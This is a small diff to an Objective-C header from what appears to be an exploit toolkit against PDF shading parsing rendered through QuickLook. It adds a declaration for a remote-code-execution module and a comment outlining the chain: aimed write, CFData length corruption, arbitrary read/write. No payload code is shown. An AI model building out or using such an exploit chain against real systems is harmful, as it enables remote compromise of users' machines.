@@ -86,6 +86,7 @@ NSString *ModAimViaQuickLook(void);  // aimed Type-5 write, rendered by QuickLoo
 // Shading5Force.m PDF builders (no longer static so the aim module can reuse them)
 int write_pdf(const char *path, uint64_t bits, int nout);
 int write_pdf4(const char *path, uint64_t mantissa, int nout, int vpr, int rows);
+NSString *ModShading5RCE(void);   // 112611 RCE chain: aimed write -> CFData length -> arbitrary R/W
 // dispatchers
 NSString *RunModule(NSString *name);
 NSString *RunRootPath(NSString *name);
